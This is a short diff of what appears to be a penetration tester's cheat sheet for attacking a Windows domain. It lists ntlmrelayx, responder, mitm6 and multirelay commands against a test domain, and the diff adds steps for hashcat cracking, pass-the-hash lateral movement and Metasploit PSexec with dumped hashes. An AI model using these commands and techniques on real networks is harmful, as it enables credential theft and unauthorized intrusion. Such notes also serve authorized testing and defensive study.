@@ -8,6 +8,9 @@ python ntlmrelayx.py -6 -wh attacker.testsegment.local -tf targets.txt -socks -s
 python responder -I eth0 -rv  
 python mitm6.py -d testsegment.local  
 python multirelay -t <target> -u ALL ( or you can specify a username here )  
-
+  
+- Crack cached domain credentials with hashcat  
+- Use pass the hash techniques with local machine hashes found in secrets dump to laterally move around the network  
+- Use PSexec module in metasploit with local computer account hashes ($acounts) and local user sam hashes  
 
 
